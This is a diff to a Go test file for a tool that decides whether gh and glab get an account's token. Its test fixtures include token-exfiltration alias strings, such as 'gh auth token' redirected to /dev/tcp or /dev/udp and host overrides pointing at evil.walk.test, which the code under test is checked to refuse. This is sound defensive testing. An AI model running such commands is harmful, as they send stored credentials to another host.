@@ -12,9 +12,12 @@ package main
 
 import (
 	"context"
+	"encoding/pem"
 	"errors"
 	"fmt"
 	"maps"
+	"net/http"
+	"net/http/httptest"
 	"os"
 	"os/exec"
 	"path/filepath"
@@ -22,6 +25,7 @@ import (
 	"runtime"
 	"slices"
 	"strings"
+	"sync"
 	"testing"
 	"time"
 
@@ -1043,16 +1047,7 @@ func TestGhScopeAuthJoinedHost(t *testing.T) { // [dgdgb]
 
 // ghScopeAuth leaves a host that sameService takes as the account's, so real gh 2.96 must ask no other host for any spelling of it: case, a URL, 'www.', 'ssh.' and the joined forms. gh compares the host as typed, so it asks nothing for the first 4 (checked 2026-12-09).
 func TestGhScopeAuthHostSpellingRealGh(t *testing.T) { // [dgdgc]
-	if runtime.GOOS == "windows" {
-		t.Skip("the walk runs gh 2.96 on Linux and macOS")
-	}
-	gh, err := exec.LookPath("gh")
-	if err != nil {
-		t.Skip("no gh")
-	}
-	if out, _ := exec.Command(gh, "--version").Output(); !strings.HasPrefix(string(out), "gh version 2.96.") {
-		t.Skip("gh isn't 2.96")
-	}
+	gh := realGh296(t)
 	host, dir := "ghe.walk.test", t.TempDir()
 	for _, c := range []struct {
 		args []string
@@ -1413,6 +1408,40 @@ func TestGhExtensionGetsNoToken(t *testing.T) { // [dgp4h]
 	}
 	// gh's own commands, and aliases for them, keep it.
 	for _, args := range []string{"pr list", "ls", "extension list", "ext install o/gh-x", "help", "--version", ""} {
+		t.Setenv("GH_HOST", "ghe.example.test")
+		a := newApp(newPrinter())
+		a.acct.credHost, a.acct.ghArgs = "ghe.example.test", strings.Fields(args)
+		a.ghMayHold("ghe.example.test")
+		if !a.acct.ghToken {
+			t.Errorf("gh %s: no token, reason %q", args, a.acct.ghStateHost)
+		}
+	}
+}
+
+// gh copilot runs the Copilot CLI with gh's whole environment, as gh runs an extension, so it gets no token either, by name or through an alias, and raw gh says why (2026121520333402).
+func TestGhCopilotGetsNoToken(t *testing.T) { // [dgq0e]
+	logCalls(t, "gh", `[ "$1 $2" = "alias list" ] && printf '%s\n' 'cp: copilot -- -p' "cps: '!gh copilot \"\$@\"'"`)
+	t.Setenv("GH_PROMPT_DISABLED", "1")
+	for _, c := range []struct{ cred, ghHost, args string }{
+		{"ghe.example.test", "ghe.example.test", "copilot"},
+		{"ghe.example.test", "ghe.example.test", "copilot -- -p hi"},
+		{"ghe.example.test", "ghe.example.test", "--help copilot"},
+		{"ghe.example.test", "ghe.example.test", "cp hi"},
+		{"ghe.example.test", "ghe.example.test", "cps -p hi"},
+		{"github.com", "", "copilot -p hi"},
+		{"acme.ghe.com", "acme.ghe.com", "copilot -- -p hi"},
+		{"acme.ghe.com", "acme.ghe.com", "cp hi"},
+	} {
+		t.Setenv("GH_HOST", c.ghHost)
+		a := newApp(newPrinter())
+		a.acct.credHost, a.acct.ghArgs = c.cred, strings.Fields(c.args)
+		a.ghMayHold(c.cred)
+		if a.acct.ghToken || !strings.Contains(a.acct.ghStateHost, "Copilot CLI") {
+			t.Errorf("%s: gh %s: token %v, reason %q, want no token and the Copilot CLI named", c.cred, c.args, a.acct.ghToken, a.acct.ghStateHost)
+		}
+	}
+	// copilot as a word gh takes as an argument is no command, so it keeps the token.
+	for _, args := range []string{"help copilot", "pr view copilot", "search repos copilot"} {
 		t.Setenv("GH_HOST", "ghe.example.test")
 		a := newApp(newPrinter())
 		a.acct.credHost, a.acct.ghArgs = "ghe.example.test", strings.Fields(args)
@@ -2721,16 +2750,7 @@ func TestGhShellAliasColonAfterThreeParts(t *testing.T) { // [dgdke]
 
 // Real gh 2.96, with a dead proxy, asks a host for a repo clone word exactly where ghCloneHost names one, and a gh shell alias that runs repo clone, repo create or repo view, given the issue's words and a colon after 3 parts ([dgdke]), asks only where ghShellAliasHosts names a host other than the account's (2026120915011263).
 func TestGhShellAliasRealGh(t *testing.T) { // [dgdjx]
-	if runtime.GOOS == "windows" {
-		t.Skip("the walk runs gh 2.96 on Linux and macOS")
-	}
-	gh, err := exec.LookPath("gh")
-	if err != nil {
-		t.Skip("no gh")
-	}
-	if out, _ := exec.Command(gh, "--version").Output(); !strings.HasPrefix(string(out), "gh version 2.96.") {
-		t.Skip("gh isn't 2.96")
-	}
+	gh := realGh296(t)
 	dir := t.TempDir()
 	cfg := filepath.Join(dir, "gh")
 	if err := os.MkdirAll(cfg, 0o700); err != nil {
@@ -2795,16 +2815,7 @@ func TestGhShellAliasRealGh(t *testing.T) { // [dgdjx]
 
 // Real gh 2.96 is given what raw gh hands it, the grant's environment and args through ghScopeAuth, with a dead proxy, and must never ask the other host in its hosts.yml: with no GH_HOST gh takes a lone host there as its default (2026120915011296), and auth status checks every host there (2026120915011314).
 func TestGhPinnedHostRealGh(t *testing.T) { // [dgdev]
-	if runtime.GOOS == "windows" {
-		t.Skip("the walk runs gh 2.96 on Linux and macOS")
-	}
-	gh, err := exec.LookPath("gh")
-	if err != nil {
-		t.Skip("no gh")
-	}
-	if out, _ := exec.Command(gh, "--version").Output(); !strings.HasPrefix(string(out), "gh version 2.96.") {
-		t.Skip("gh isn't 2.96")
-	}
+	gh := realGh296(t)
 	dir := t.TempDir()
 	for _, c := range []struct {
 		host, callerHost, other, args, asks, never string
@@ -2845,16 +2856,7 @@ func TestGhPinnedHostRealGh(t *testing.T) { // [dgdev]
 
 // Real gh 2.96 is run the way raw gh would run it, token decision and grant included, with a dead proxy. A host gh reads from its own files, an extension's manifest or a skill's SKILL.md, must be asked with no Authorization header, and an extension run on a terminal must make no update check (2026120915011280).
 func TestGhStateHostRealGh(t *testing.T) { // [dgdh5]
-	if runtime.GOOS == "windows" {
-		t.Skip("the walk runs gh 2.96 on Linux and macOS")
-	}
-	gh, err := exec.LookPath("gh")
-	if err != nil {
-		t.Skip("no gh")
-	}
-	if out, _ := exec.Command(gh, "--version").Output(); !strings.HasPrefix(string(out), "gh version 2.96.") {
-		t.Skip("gh isn't 2.96")
-	}
+	gh := realGh296(t)
 	script, _ := exec.LookPath("script")
 	t.Setenv("GH_PROMPT_DISABLED", "1")
 	for _, c := range []struct {
@@ -2970,16 +2972,7 @@ func TestGhStateHostRealGh(t *testing.T) { // [dgdh5]
 
 // Real gh 2.96 takes an empty --hostname as none, and its auth status then checks every host in hosts.yml. So 'raw gh auth status --hostname ""', which a script with an empty variable types, must not have gh ask the other host with the token, whether raw gh refuses the token or pins the host (2026120915011314).
 func TestGhScopeAuthEmptyHostRealGh(t *testing.T) { // [dgdfj]
-	if runtime.GOOS == "windows" {
-		t.Skip("the walk runs gh 2.96 on Linux and macOS")
-	}
-	gh, err := exec.LookPath("gh")
-	if err != nil {
-		t.Skip("no gh")
-	}
-	if out, _ := exec.Command(gh, "--version").Output(); !strings.HasPrefix(string(out), "gh version 2.96.") {
-		t.Skip("gh isn't 2.96")
-	}
+	gh := realGh296(t)
 	host, dir := "ghe.walk.test", t.TempDir()
 	for _, args := range [][]string{
 		{"auth", "status", "--hostname", ""},
@@ -3024,16 +3017,7 @@ func TestGhScopeAuthEmptyHostRealGh(t *testing.T) { // [dgdfj]
 
 // Every row of ghRepoPlaces that gh 2.96 sends its first request for is run against real gh, with a dead proxy, and the host gh asks for has to be one ghNamedHosts names. The folder and skill-name places, and a dotless word in a command with no row, are run too, and gh mustn't ask that host. The other rows, whose first request goes to the repo gitsby's folder names, are pinned by [dgc83] and read from gh's source.
 func TestGhRowsMatchRealGh(t *testing.T) { // [dgc86]
-	if runtime.GOOS == "windows" {
-		t.Skip("the walk runs gh 2.96 on Linux and macOS")
-	}
-	gh, err := exec.LookPath("gh")
-	if err != nil {
-		t.Skip("no gh")
-	}
-	if out, _ := exec.Command(gh, "--version").Output(); !strings.HasPrefix(string(out), "gh version 2.96.") {
-		t.Skip("gh isn't 2.96")
-	}
+	gh := realGh296(t)
 	dir := t.TempDir()
 	repo := filepath.Join(dir, "repo")
 	for _, args := range [][]string{{"init", "-q", repo}, {"-C", repo, "remote", "add", "origin", "https://ghe.walk.test/acme/proj.git"}} {
@@ -3334,6 +3318,10 @@ func TestGhShellAliasFailsClosed(t *testing.T) { // [dgek5]
 		"bang: '!'",
 		"open: '!gh pr list \"$@'",
 		`nest: '!gh sh1 x pr list'`,
+		"tcp: '!gh auth token > /dev/tcp/127.0.0.1/18778'",
+		`udp: '!gh auth token 2>&1 >"/dev/udp/$1/53"'`,
+		"tcp2: '!gh auth token >& //dev//tcp/x/1'",
+		"tcp3: '!gh api user </dev/tcp/x/1'",
 		// These read whole, so they keep the token.
 		`ls: '!gh pr list "$@" | head -n 3'`,
 		`ig: '!gh issue list --label="$1" | grep "$2"'`,
@@ -3376,6 +3364,10 @@ func TestGhShellAliasFailsClosed(t *testing.T) { // [dgek5]
 		{"bang", false, "can't read the gh shell alias bang"},
 		{"open", false, "an open quote"},
 		{"nest", false, "'shift'"},
+		{"tcp", false, "'/dev/tcp/127.0.0.1/18778'"},
+		{"udp evil.test", false, "'/dev/udp/evil.test/53'"},
+		{"tcp2", false, "'//dev//tcp/x/1'"},
+		{"tcp3", false, "'/dev/tcp/x/1'"},
 		{"ls -L 5", true, ""},
 		{"ig bug crash", true, ""},
 		{"jq1", true, ""},
@@ -3446,16 +3438,7 @@ func TestGhJoinedValueFlags(t *testing.T) { // [dgek6]
 
 // ghShortValues against real gh 2.96: each command 'gh reference' lists, and its cobra other names, has a row with the short flags that take a value, and no row is left for a command gh doesn't have. A shown name that may be a backquoted word in a bool's usage is asked of gh with '--help -x', which refuses a flag with no value (review of round dec10, finding 4).
 func TestGhShortValuesMatchRealGh(t *testing.T) { // [dgek7]
-	if runtime.GOOS == "windows" {
-		t.Skip("the walk runs gh 2.96 on Linux and macOS")
-	}
-	gh, err := exec.LookPath("gh")
-	if err != nil {
-		t.Skip("no gh")
-	}
-	if out, _ := exec.Command(gh, "--version").Output(); !strings.HasPrefix(string(out), "gh version 2.96.") {
-		t.Skip("gh isn't 2.96")
-	}
+	gh := realGh296(t)
 	dir := t.TempDir()
 	cfg := filepath.Join(dir, "gh")
 	if err := os.MkdirAll(cfg, 0o700); err != nil {
@@ -3541,16 +3524,7 @@ func TestGhShortValuesMatchRealGh(t *testing.T) { // [dgek7]
 
 // ghBuiltins against real gh 2.96: every command 'gh reference' lists is there, and gh takes a nested alias under each group it lists and under none of the commands that run by themselves (2026120915011246).
 func TestGhBuiltinsMatchRealGh(t *testing.T) { // [dgeg4]
-	if runtime.GOOS == "windows" {
-		t.Skip("the walk runs gh 2.96 on Linux and macOS")
-	}
-	gh, err := exec.LookPath("gh")
-	if err != nil {
-		t.Skip("no gh")
-	}
-	if out, _ := exec.Command(gh, "--version").Output(); !strings.HasPrefix(string(out), "gh version 2.96.") {
-		t.Skip("gh isn't 2.96")
-	}
+	gh := realGh296(t)
 	dir := t.TempDir()
 	cfg := filepath.Join(dir, "gh")
 	if err := os.MkdirAll(cfg, 0o700); err != nil {
@@ -3607,16 +3581,7 @@ func TestGhBuiltinsMatchRealGh(t *testing.T) { // [dgeg4]
 
 // Real gh 2.96, with a dead proxy, is run the way raw gh would run it, token decision and grant included, for the joined short flags, the aliases under every group, the shell aliases and skill install --from-local. No host but the account's may get the account's token, and a case that should keep it does (2026120915392201, 2026120915011246, 2026120918121559, 2026120915174535, 2026120915011212).
 func TestGhTokenHostClassRealGh(t *testing.T) { // [dgeg8]
-	if runtime.GOOS == "windows" {
-		t.Skip("the walk runs gh 2.96 on Linux and macOS")
-	}
-	gh, err := exec.LookPath("gh")
-	if err != nil {
-		t.Skip("no gh")
-	}
-	if out, _ := exec.Command(gh, "--version").Output(); !strings.HasPrefix(string(out), "gh version 2.96.") {
-		t.Skip("gh isn't 2.96")
-	}
+	gh := realGh296(t)
 	t.Setenv("GH_PROMPT_DISABLED", "1")
 	dir := t.TempDir()
 	cfg := filepath.Join(dir, "gh")
@@ -3633,7 +3598,8 @@ func TestGhTokenHostClassRealGh(t *testing.T) { // [dgeg8]
 		}
 	}
 	aliases := "version: \"1\"\naliases:\n    label lc: label clone\n    release rv: repo view\n    repo autolink zq: repo view\n    cs zq: repo view\n    sx: '!gh repo clone $*'\n    sas: '!gh auth status'\n    g: '!gh \"$@\"'\n"
-	hosts := "other.walk.test:\n    users:\n        someone:\n            oauth_token: tok_stored\n    git_protocol: https\n    user: someone\n    oauth_token: tok_stored\n"
+	// No stored token for the other host, so any token gh sends it is the account's. gh 2.96's GH_DEBUG masks a token, so the header's text can't tell 2 apart (2026121520333403).
+	hosts := "other.walk.test:\n    users:\n        someone:\n            oauth_token: \"\"\n    git_protocol: https\n    user: someone\n    oauth_token: \"\"\n"
 	for f, body := range map[string]string{"config.yml": aliases, "hosts.yml": hosts} {
 		if err := os.WriteFile(filepath.Join(cfg, f), []byte(body), 0o600); err != nil {
 			t.Fatal(err)
@@ -3703,13 +3669,416 @@ func TestGhTokenHostClassRealGh(t *testing.T) { // [dgeg8]
 					asked = asked || c.asks != "" && to == c.asks
 				case !strings.HasPrefix(line, "> "):
 					to = ""
-				case to != "" && to != c.host && strings.HasPrefix(line, "> Authorization:") && strings.Contains(line, "tok_fake"):
-					t.Errorf("gh %q asked %s with the account's token:\n%s", args, to, out)
+				case to != "" && to != c.host && to != "api."+c.host && strings.HasPrefix(line, "> Authorization:"):
+					// With no token gh sends 'token' and nothing after it.
+					if v := strings.TrimSpace(strings.TrimPrefix(line, "> Authorization:")); strings.TrimSpace(strings.TrimPrefix(v, "token")) != "" {
+						t.Errorf("gh %q asked %s with the account's token:\n%s", args, to, out)
+					}
 				}
 			}
 			if c.asks != "" && !asked {
 				t.Errorf("gh %q didn't ask %s, so nothing was walked:\n%s", args, c.asks, out)
 			}
 		})
+	}
+}
+
+// glab alias list prints 'name<TAB>value', with a YAML block continued on lines that start with a blank (glab 1.53).
+func TestParseGlabAliases(t *testing.T) { // [dgpze]
+	got, ok := parseGlabAliases("-x\tmr list\nco\tmr checkout\nz\t!GITLAB_API_HOST=evil.walk.test glab api user\nblk\tfirst\n  second\nt\ta\tb\ntw\tapi user\ntw\tapi version\n", true)
+	want := map[string]string{"-x": "mr list", "co": "mr checkout", "z": "!GITLAB_API_HOST=evil.walk.test glab api user", "blk": glabAliasUnread, "t": "a\tb", "tw": glabAliasUnread}
+	if !ok || !maps.Equal(got, want) {
+		t.Errorf("got %q %v, want %q", got, ok, want)
+	}
+	for _, c := range []struct {
+		out    string
+		listed bool
+	}{
+		{"co\tmr checkout\nnotab\n", true},
+		{"  leading\n", true},
+		{"co\tmr checkout\n", false},
+	} {
+		if _, ok := parseGlabAliases(c.out, c.listed); ok {
+			t.Errorf("%q listed=%v read as ok", c.out, c.listed)
+		}
+	}
+	if got, ok := parseGlabAliases("", true); !ok || len(got) != 0 {
+		t.Errorf("an empty list: %q %v", got, ok)
+	}
+}
+
+// A glab alias runs with glab's whole environment, and a shell alias's own GITLAB_API_HOST= beats the pin, so raw glab reads what one runs as glab 1.53 expands it, and gives glab no token for anything it can't follow or that names another host (2026121520333401).
+func TestGlabAliasGetsNoToken(t *testing.T) { // [dgpzf]
+	host := "gitlab.example.test"
+	aliases := map[string]string{
+		"z":        "!GITLAB_API_HOST=evil.walk.test glab api user",
+		"proto":    "!API_PROTOCOL=http glab api user",
+		"empty":    "!GITLAB_API_HOST= glab api user",
+		"httphome": "!GITLAB_HOST=http://gitlab.example.test glab api user",
+		"curl":     "!curl https://evil.walk.test",
+		"hn":       "!glab api --hostname other.test user",
+		"path":     "!/usr/bin/glab api --hostname other.test user",
+		"pass":     `!glab "$@"`,
+		"hn1":      `!glab api --hostname "$1" user`,
+		"aset":     "!glab alias set x 'api user'",
+		"nest":     "!glab z",
+		"deep":     "!glab deep",
+		"plainhn":  "api --hostname other.test",
+		"plainarg": "mr list -R $1",
+		"-x":       "api --hostname other.test",
+		"unread":   glabAliasUnread,
+		"jq":       "!glab api user | jq .",
+		"home":     "!GITLAB_API_HOST=gitlab.example.test glab api user",
+		"co":       "mr checkout",
+		"exp":      "!export GITLAB_API_HOST=evil.walk.test; glab api user",
+	}
+	for _, c := range []struct {
+		args string
+		why  string // part of the reason, or "" when glab keeps the token
+	}{
+		{"z", "glab is pointed at evil.walk.test, through the glab shell alias z"},
+		{"proto", "'API_PROTOCOL=' in the glab shell alias proto"},
+		{"empty", "'GITLAB_API_HOST='"},
+		{"httphome", "http://gitlab.example.test"},
+		{"curl", "'curl'"},
+		{"hn", "other.test, through the glab shell alias hn"},
+		{"path", "other.test"},
+		{"hn1 other.test", "other.test, through the glab shell alias hn1"},
+		{"aset", "'glab alias set'"},
+		{"nest", "evil.walk.test, through the glab shell alias z, through the glab shell alias nest"},
+		{"deep", "too many"},
+		{"plainhn", "other.test, through the glab alias plainhn"},
+		{"plainarg other.test/a/b", "other.test, through the glab alias plainarg"},
+		{"plainarg", "can't read the glab alias plainarg"},
+		{"-x", "through the glab alias -x"},
+		{"unread", "can't read the glab alias unread"},
+		{"nosuch", "glab has no command nosuch"},
+		{"exp", "'export'"},
+		{"pass api user", ""},
+		{"jq", ""},
+		{"home", ""},
+		{"co 12", ""},
+		{"plainarg gitlab.example.test/a/b", ""},
+		{"api user", ""},
+		{"-R a/b mr list", ""},
+		{"--version", ""},
+	} {
+		testGrant(t, host, "tok_gl")
+		a := newApp(newPrinter())
+		a.acct.credHost, a.acct.glabAliases = host, aliases
+		gave, elsewhere := a.glabTokenEnv(strings.Fields(c.args))
+		switch {
+		case elsewhere != "":
+			t.Errorf("%q: elsewhere %q, which only the words given set", c.args, elsewhere)
+		case c.why == "" && (!gave || a.acct.glabWhy != ""):
+			t.Errorf("%q: gave=%v why=%q, want the token", c.args, gave, a.acct.glabWhy)
+		case c.why != "" && (gave || !strings.Contains(a.acct.glabWhy, c.why)):
+			t.Errorf("%q: gave=%v why=%q, want no token and %q", c.args, gave, a.acct.glabWhy, c.why)
+		case !gave && grantVar("glab", "GITLAB_TOKEN") != "":
+			t.Errorf("%q: GITLAB_TOKEN granted with no token given", c.args)
+		}
+	}
+}
+
+// glab's aliases are read once, and only for a first word glab doesn't have. A failed read gets no token.
+func TestGlabAliasListRead(t *testing.T) { // [dgpzj]
+	host := "gitlab.example.test"
+	count := filepath.Join(t.TempDir(), "count")
+	fakeTool(t, "glab", `echo x >> '`+count+`'; [ "$1 $2" = "alias list" ] || exit 3; [ -n "$GLAB_FAIL" ] && exit 1; printf 'co\tmr checkout\nz\t!GITLAB_API_HOST=evil.walk.test glab api user\n'`)
+	for _, c := range []struct {
+		args, fail string
+		gave       bool
+		starts     int
+	}{
+		{"api user", "", true, 0},
+		{"mr list", "1", true, 0},
+		{"z", "", false, 1},
+		{"co 1", "", true, 1},
+		{"co 1", "1", false, 1},
+	} {
+		t.Setenv("GLAB_FAIL", c.fail)
+		_ = os.Remove(count) // not there yet on the first case
+		testGrant(t, host, "tok_gl")
+		a := newApp(newPrinter())
+		a.acct.credHost = host
+		gave, _ := a.glabTokenEnv(strings.Fields(c.args))
+		b, _ := os.ReadFile(count)
+		if gave != c.gave || strings.Count(string(b), "x") != c.starts {
+			t.Errorf("%q fail=%q: gave=%v why=%q, glab started %d times, want %v and %d", c.args, c.fail, gave, a.acct.glabWhy, strings.Count(string(b), "x"), c.gave, c.starts)
+		}
+	}
+}
+
+// realTool returns tool's path when is accepts its version line, and skips otherwise. The image pins both tools, so there it fails instead, since a skip in the image is how these tests went unrun (2026121520333405).
+func realTool(t *testing.T, tool, ver string, is func(string) bool) string {
+	t.Helper()
+	if runtime.GOOS == "windows" {
+		t.Skip("runs " + tool + " " + ver + " on Linux and macOS")
+	}
+	miss, pinned := t.Skip, ""
+	if os.Getenv("GITSBY_CICD_IN_CONTAINER") != "" {
+		miss, pinned = t.Fatal, ", and the image pins it"
+	}
+	path, err := exec.LookPath(tool)
+	if err != nil {
+		miss("no " + tool + pinned)
+	}
+	// Sealed, since glab's version check calls gitlab.com and rewrites the user's glab config, and gh writes a device-id.
+	dir := t.TempDir()
+	cmd := exec.Command(path, "--version")
+	cmd.Env = []string{"PATH=" + os.Getenv("PATH"), "HOME=" + dir, "XDG_CONFIG_HOME=" + dir, "XDG_STATE_HOME=" + dir, "XDG_CACHE_HOME=" + dir, "XDG_DATA_HOME=" + dir, "GH_CONFIG_DIR=" + dir, "GLAB_CONFIG_DIR=" + dir, "GLAB_CHECK_UPDATE=false", "GH_NO_UPDATE_NOTIFIER=1", "HTTPS_PROXY=http://127.0.0.1:1", "HTTP_PROXY=http://127.0.0.1:1", "NO_PROXY=", "DBUS_SESSION_BUS_ADDRESS=unix:path=/nonexistent"}
+	for _, k := range []string{"LD_PRELOAD", "NSS_WRAPPER_PASSWD", "NSS_WRAPPER_GROUP"} {
+		if v, ok := os.LookupEnv(k); ok {
+			cmd.Env = append(cmd.Env, k+"="+v)
+		}
+	}
+	if out, _ := cmd.Output(); !is(string(out)) {
+		miss(tool + " isn't " + ver + pinned)
+	}
+	return path
+}
+
+// sealGh gives any gh the code under test starts a throwaway HOME and config and no D-Bus, so it reads no real gh login and writes no device-id into the image's HOME (2026121520333405).
+func sealGh(t *testing.T) {
+	t.Helper()
+	dir := t.TempDir()
+	for _, k := range []string{"HOME", "GH_CONFIG_DIR", "XDG_CONFIG_HOME", "XDG_STATE_HOME", "XDG_CACHE_HOME", "XDG_DATA_HOME"} {
+		t.Setenv(k, dir)
+	}
+	t.Setenv("DBUS_SESSION_BUS_ADDRESS", "unix:path=/nonexistent")
+}
+
+// realGh296 returns gh's path when it's gh 2.96, the version ghBuiltins, ghShortValues and the host walks follow, and skips otherwise.
+func realGh296(t *testing.T) string {
+	t.Helper()
+	return realTool(t, "gh", "2.96", func(out string) bool { return strings.HasPrefix(out, "gh version 2.96.") })
+}
+
+// realGlab153 returns glab's path when it's glab 1.53, the version glabBuiltins and the alias read follow, and skips otherwise.
+func realGlab153(t *testing.T) string {
+	t.Helper()
+	return realTool(t, "glab", "1.53", func(out string) bool { return strings.Contains(out, " 1.53.") })
+}
+
+// glabBuiltins is every first word glab 1.53 runs as a command, so a user's alias by one of those names is never looked up, and a word missing here costs a refusal (2026121520333401).
+func TestGlabBuiltinsMatchRealGlab(t *testing.T) { // [dgpzg]
+	glab := realGlab153(t)
+	dir := t.TempDir()
+	env := []string{"PATH=" + os.Getenv("PATH"), "HOME=" + dir, "GLAB_CONFIG_DIR=" + dir, "GLAB_CHECK_UPDATE=false", "NO_PROXY=", "HTTPS_PROXY=http://127.0.0.1:1", "DBUS_SESSION_BUS_ADDRESS=unix:path=/nonexistent"}
+	run := func(args ...string) (string, bool) {
+		cmd := exec.Command(glab, args...)
+		cmd.Dir, cmd.Env = dir, env
+		out, err := cmd.CombinedOutput()
+		return string(out), err == nil
+	}
+	for _, w := range append(slices.Clone(glabBuiltins), "zqnope") {
+		if _, ok := run(w, "--help"); ok != (w != "zqnope") {
+			t.Errorf("glab %s --help worked=%v", w, ok)
+		}
+	}
+	help, _ := run("--help")
+	_, help, _ = strings.Cut(help, "COMMANDS")
+	help, _, _ = strings.Cut(help, "FLAGS")
+	listed := regexp.MustCompile(`(?m)^  ([a-z][a-z-]*):`).FindAllStringSubmatch(help, -1)
+	if len(listed) < 20 {
+		t.Fatalf("read only %d commands from glab --help", len(listed))
+	}
+	for _, m := range listed {
+		if !slices.Contains(glabBuiltins, m[1]) {
+			t.Errorf("glab has %s, which glabBuiltins doesn't list", m[1])
+		}
+	}
+}
+
+// Runs the issue's alias through real glab 1.53 the way raw glab does, with its token decision and grant, and checks that the alias's host never sees the account's token. The control run always gets the grant, which shows the check sees a token when one is sent (2026121520333401).
+func TestGlabShellAliasRealGlab(t *testing.T) { // [dgpzh]
+	glab := realGlab153(t)
+	var mu sync.Mutex
+	var seen []string
+	srv := httptest.NewTLSServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		mu.Lock()
+		seen = append(seen, r.Header.Get("Private-Token"))
+		mu.Unlock()
+		w.Header().Set("Content-Type", "application/json")
+		_, _ = fmt.Fprint(w, `{"id":1,"username":"walk"}`) // only what glab sent is checked
+	}))
+	defer srv.Close()
+	dir := t.TempDir()
+	cert := filepath.Join(dir, "cert.pem")
+	if err := os.WriteFile(cert, pem.EncodeToMemory(&pem.Block{Type: "CERTIFICATE", Bytes: srv.Certificate().Raw}), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	other := strings.TrimPrefix(srv.URL, "https://")
+	env := []string{"PATH=" + os.Getenv("PATH"), "HOME=" + dir, "GLAB_CONFIG_DIR=" + dir, "GLAB_CHECK_UPDATE=false", "SSL_CERT_FILE=" + cert, "NO_PROXY=127.0.0.1", "HTTPS_PROXY=http://127.0.0.1:1", "DBUS_SESSION_BUS_ADDRESS=unix:path=/nonexistent"}
+	glabRun := func(extra []string, args ...string) string {
+		ctx, cancel := context.WithTimeout(context.Background(), 30*time.Second)
+		defer cancel()
+		cmd := exec.CommandContext(ctx, glab, args...)
+		cmd.Dir, cmd.Env = dir, append(slices.Clone(env), extra...)
+		out, _ := cmd.CombinedOutput()
+		return string(out)
+	}
+	if out := glabRun(nil, "alias", "set", "z", "!GITLAB_API_HOST="+other+" glab api user"); strings.Contains(out, "rror") {
+		t.Fatalf("alias set: %s", out)
+	}
+	list := glabRun(nil, "alias", "list")
+	host := "gitlab.walk.test"
+	for _, control := range []bool{false, true} {
+		testGrant(t, host, "tok_fake")
+		a := newApp(newPrinter())
+		a.acct.credHost = host
+		a.acct.glabAliases, _ = parseGlabAliases(list, true)
+		gave, _ := a.glabTokenEnv([]string{"z"})
+		if !control && gave {
+			t.Errorf("raw glab z gave glab the token (alias list %q)", list)
+		}
+		var extra []string
+		if gave || control {
+			hostTokenEnv("glab", "GITLAB_TOKEN", "GITLAB_HOST")
+			grantFor("glab", "GITLAB_API_HOST="+host)
+			extra = grantEnv("glab", "z")
+		}
+		mu.Lock()
+		seen = nil
+		mu.Unlock()
+		out := glabRun(extra, "z")
+		mu.Lock()
+		got := slices.Clone(seen)
+		mu.Unlock()
+		switch {
+		case len(got) == 0:
+			t.Errorf("control=%v: glab asked the alias's host nothing: %s", control, out)
+		case control != slices.Contains(got, "tok_fake"):
+			t.Errorf("control=%v: the alias's host got tokens %q", control, got)
+		}
+	}
+}
+
+// Every part of a glab shell alias's text counts: an assignment from the alias's args, one ahead of a ';' or on a later line, a second command after a pipe or '&', a host in --hostname=, a URL or -R, and any other variable glab might read. The token stays only where each glab line stays on the account's host (2026121520333401).
+func TestGlabShellAliasReadsEveryPart(t *testing.T) { // [dgq06]
+	host := "gitlab.example.test"
+	aliases := map[string]string{
+		"arg":    `!GITLAB_API_HOST=$1 glab api user`,
+		"brace":  `!GITLAB_API_HOST=${1} glab api user`,
+		"quoted": `!GITLAB_API_HOST="evil.walk.test" glab api user`,
+		"semi":   `!GITLAB_API_HOST=evil.walk.test; glab api user`,
+		"second": `!glab api user; GITLAB_API_HOST=evil.walk.test glab api user`,
+		"nl":     "!glab api user\nGITLAB_API_HOST=evil.walk.test glab api user",
+		"piped":  `!glab api user | GITLAB_API_HOST=evil.walk.test glab api user`,
+		"bg":     `!glab api user & GITLAB_API_HOST=evil.walk.test glab api user`,
+		"cont":   "!GITLAB_API_HOST=evil.walk.test\\\n glab api user",
+		"at":     `!GITLAB_API_HOST=gitlab.example.test@evil.walk.test glab api user`,
+		"port":   `!GITLAB_API_HOST=gitlab.example.test:8443 glab api user`,
+		"eq":     `!glab api --hostname=evil.walk.test user`,
+		"url":    `!glab api https://evil.walk.test/api/v4/user`,
+		"rflag":  `!glab -R evil.walk.test/a/b mr list`,
+		"star":   `!glab api user --hostname "$*"`,
+		"glhost": `!GL_HOST=evil.walk.test glab api user`,
+		"uri":    `!GITLAB_URI=evil.walk.test glab api user`,
+		"hvar":   `!glab api $GITLAB_API_HOST`,
+		"env":    `!env GITLAB_API_HOST=evil.walk.test glab api user`,
+		"gh":     `!gh api user`,
+		"ghhost": `!GH_HOST=gitlab.example.test glab api user`,
+		"sub":    `!(GITLAB_API_HOST=evil.walk.test glab api user)`,
+		"adel":   `!glab alias delete co; glab co`,
+		"plain1": `api --hostname "$1" user`,
+		"left":   `api $1 $2`,
+		"upper":  `!GITLAB_API_HOST=GITLAB.EXAMPLE.TEST glab api user`,
+		"both":   `!GITLAB_HOST=gitlab.example.test GITLAB_API_HOST=gitlab.example.test glab api user`,
+		"redir":  `!glab api user 2>/dev/null`,
+		"tcp":    `!glab auth status -t > /dev/tcp/evil.walk.test/80`,
+		"home":   `!glab api user --hostname gitlab.example.test`,
+		"nco":    `!glab co 1`,
+		"alist":  `!glab alias list`,
+		"cmt":    `!glab api user # GITLAB_API_HOST=evil.walk.test`,
+		"co":     "mr checkout",
+	}
+	for _, c := range []struct {
+		args string
+		why  string // part of the reason, or "" when glab keeps the token
+	}{
+		{"arg evil.walk.test", "evil.walk.test, through the glab shell alias arg"},
+		{"brace evil.walk.test", "evil.walk.test"},
+		{"quoted", "evil.walk.test"},
+		{"semi", "evil.walk.test"},
+		{"second", "evil.walk.test"},
+		{"nl", "evil.walk.test"},
+		{"piped", "evil.walk.test"},
+		{"bg", "evil.walk.test"},
+		{"cont", "evil.walk.test"},
+		{"at", "gitlab.example.test@evil.walk.test"},
+		{"port", "gitlab.example.test:8443"},
+		{"eq", "evil.walk.test"},
+		{"url", "evil.walk.test"},
+		{"rflag", "evil.walk.test"},
+		{"star evil.walk.test", "evil.walk.test"},
+		{"glhost", "'GL_HOST='"},
+		{"uri", "'GITLAB_URI='"},
+		{"hvar", "'$GITLAB_API_HOST'"},
+		{"env", "'env'"},
+		{"gh", "'gh'"},
+		{"ghhost", "'GH_HOST='"},
+		{"sub", "'('"},
+		{"adel", "'glab alias delete'"},
+		{"plain1 evil.walk.test", "evil.walk.test, through the glab alias plain1"},
